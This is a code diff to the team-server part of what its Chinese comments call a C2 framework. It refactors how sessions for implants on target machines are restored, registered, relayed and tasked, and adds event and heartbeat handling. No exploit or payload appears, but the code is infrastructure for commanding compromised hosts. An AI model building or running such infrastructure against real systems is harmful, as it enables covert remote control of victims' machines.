@@ -10,13 +10,16 @@ from ..common import codec
 from ..common.config import Config
 from ..common.protocol import (MSG_CONTROL, MSG_ERROR, MSG_PING, MSG_POLL,
                                MSG_PONG, MSG_REGISTER, MSG_REGISTER_ACK,
-                               MSG_RESULT, MSG_RELAY, MSG_STREAM, MSG_TASK,
+                               MSG_EVENT, MSG_RESULT, MSG_RELAY, MSG_STREAM, MSG_TASK,
                                Handshake, ProtocolError,
                                derive_psk, envelope, now_ms, parse_envelope)
 from ..common.purecrypto import x25519_keypair
 from ..common.protocol_v4 import load_or_create_p256_key
 from .registry import KEEP_DEAD, Registry, Session
 from .store import Store
+from .meta import dump_meta, load_meta, parse_caps, update_register_meta
+from .events import dispatch_event
+from .relay_route import handle_relay_msg
 
 def _clamp_int(v, default, lo, hi):
     """把任意输入转成 [lo, hi] 内的整数，转不了就返回 default。
@@ -87,22 +90,7 @@ class TeamServer:
                 continue
 
     def _restore_sessions(self):
-        """把 DB 里上次运行留下的会话记录装回内存 registry。
-
-        不这么做的话，服务重启（改配置、升级、崩溃拉起）之后控制台是一张
-        空表，要等每台目标机下次重连才逐台冒出来。C2 的会话是按 build_id
-        复用 id 的（见 listeners 的复用逻辑），记录本来就还在 DB 里，
-        只是没人把它读回来。
-
-        注意与 reset_alive 的分工：那边把 alive 抹成 0，是「不知道还在不在」
-        而不是「已经死了」。这里装回来时同样置 alive=False —— 进程刚起，
-        没有任何一条连接，声称在线就是撒谎。区别在于**记录还在**：
-        操作员能看到这台机器上次什么时候联系的、跑过什么命令、build 是哪个，
-        而不是对着空表干等。
-
-        真正在线与否，等载荷重连时 touch_session / _on_register 写回。
-        静默超 KEEP_DEAD 的才由 sweep 摘掉。
-        """
+        """把 DB 里上次运行留下的会话记录装回内存 registry（1.1.2 起 meta 用 JSON + 兼容旧 str(dict)）。"""
         try:
             rows = self.store.list_sessions()
         except Exception:
@@ -152,11 +140,11 @@ class TeamServer:
                     pass            # 进程刚起，一条连接都没有。标成离线是诚实，
             # 载荷重连时会被 touch_session 拉回 True。
             s.alive = False
+            s.meta = load_meta(r.get("meta"))
             try:
-                import json
-                s.meta = json.loads(r.get("meta") or "{}")
+                s.next_beat_s = int(s.meta.get("next_beat_s") or 0)
             except Exception:
-                s.meta = {}
+                s.next_beat_s = 0
             self.registry.add(s)
 
     def register_build(self, build_id: bytes, token: bytes, meta: dict):
@@ -249,6 +237,7 @@ class TeamServer:
         # listeners.py 里收到数据帧那一行兜底，一旦载荷主循环卡住几分钟，
         # sweep 就把它判死并主动 close，表现为跑着跑着自己下线。
         self.registry.touch(sess.id)
+        self._note_beat(sess, body)
 
         if mtype == MSG_REGISTER:
             self._on_register(sess, body)
@@ -269,7 +258,7 @@ class TeamServer:
                 # 帧进了内核缓冲区就没了，任务永久停在「已发送」。
                 try:
                     self.store.requeue_stale(sess.id, older_than=max(
-                        120, int(sess.sleep or 5) * 3))
+                        120, int(max(sess.sleep or 5, getattr(sess, "next_beat_s", 0) or 0)) * 3))
                 except Exception:
                     pass
                 backlog = self._take_tasks(sess)
@@ -293,39 +282,13 @@ class TeamServer:
             out.append(envelope(MSG_PONG, {"ts": now_ms()}))
 
         elif mtype == MSG_RELAY:
-            rid = body.get("rid")
-            act = body.get("action")
-            if act == "open" and rid:
-                # 父节点开放一条中继管道：同步注册回调，随后数据帧才不会丢
-                from .listeners import serve_relay
-                serve_relay(self, sess, rid)
-            elif act == "data" and rid:
-                cb = sess.streams.get(rid)
-                if cb:
-                    cb(body.get("data") or b"", False)
-            elif act == "close" and rid:
-                cb = sess.streams.pop(rid, None)
-                if cb:
-                    cb(b"", True)
-            else:
-                # 兼容旧路径：内层是已解密信封，交给子会话处理
-                child_id = body.get("child")
-                child = self.registry.get(child_id) if child_id else None
-                inner = body.get("inner")
-                if child and isinstance(inner, (bytes, bytearray)):
-                    try:
-                        sub = parse_envelope(bytes(inner))
-                        resp = self.handle(child, sub)
-                        for r in resp:
-                            out.append(envelope(MSG_RELAY, {"child": child_id, "inner": r}))
-                    except ProtocolError:
-                        pass
-                else:
-                    out.append(envelope(MSG_ERROR, {"msg": "relay 目标不存在"}))
-
+            handle_relay_msg(self, sess, body, out)
         elif mtype == MSG_CONTROL:
             self._on_control(sess, body)
             out.append(envelope(MSG_PONG, {"ts": now_ms()}))
+
+        elif mtype == MSG_EVENT:
+            self._on_event(sess, body)
 
         else:
             out.append(envelope(MSG_ERROR, {"msg": "未知消息类型 %r" % mtype}))
@@ -387,7 +350,7 @@ class TeamServer:
                     pid=sess.pid, ip=sess.ip, transport=sess.transport,
                     parent_id=sess.parent_id, sleep=sess.sleep,
                     jitter=sess.jitter, alive=0, host_uid=sess.host_uid,
-                    meta=str(sess.meta)[:2000])
+                    meta=dump_meta(sess.meta))
                 self.store.mark_dead(old)
             except Exception:
                 pass
@@ -411,21 +374,36 @@ class TeamServer:
         sess.sleep = _clamp_int(body.get("sleep"), sess.sleep, 1, 86400)
         sess.jitter = _clamp_int(body.get("jitter"), sess.jitter, 0, 90)
         # 中继子会话的父节点由 relay 管道确定，不被空值覆盖
-        if body.get("parent"):
+        if body.get("parent") and sess.transport != "relay":
             sess.parent_id = str(body["parent"])
-        sess.meta = {k: v for k, v in body.items()
-                     if k not in ("hostname", "username", "os", "arch", "pid",
-                                  "host_uid")}
+        update_register_meta(sess, body)
         sess.last_seen = now_ms()
         self.store.upsert_session(
             sess.id, build_id=sess.build_id, hostname=sess.hostname,
             username=sess.username, os=sess.os, arch=sess.arch, pid=sess.pid,
             ip=sess.ip, transport=sess.transport, parent_id=sess.parent_id,
             sleep=sess.sleep, jitter=sess.jitter, alive=1,
-            host_uid=sess.host_uid, meta=str(sess.meta)[:2000])
+            host_uid=sess.host_uid, meta=dump_meta(sess.meta))
         self.store.log("info", sess.id, "上线 %s@%s (%s/%s)" %
                        (sess.username, sess.hostname, sess.os, sess.arch))
         self.registry.publish("session_update", sess.info())
+
+    def _note_beat(self, sess: Session, body: dict):
+        nxt = body.get("next")
+        if isinstance(nxt, (int, float)) and not isinstance(nxt, bool):
+            if 1 <= nxt <= 86400:
+                sess.next_beat_s = float(nxt)
+
+    def _on_event(self, sess: Session, body: dict):
+        try:
+            dispatch_event(self, sess, body)
+        except Exception:
+            pass
+
+    def send_control(self, sess: Session, action: str, seq: int = 0, **fields) -> bool:
+        body = {"action": action, "seq": seq}
+        body.update(fields)
+        return self.send(sess, envelope(MSG_CONTROL, body))
 
     def _take_tasks(self, sess: Session):
         # 取出与标记已发必须在会话锁内完成。HTTP 植入体可能并发发多个轮询，
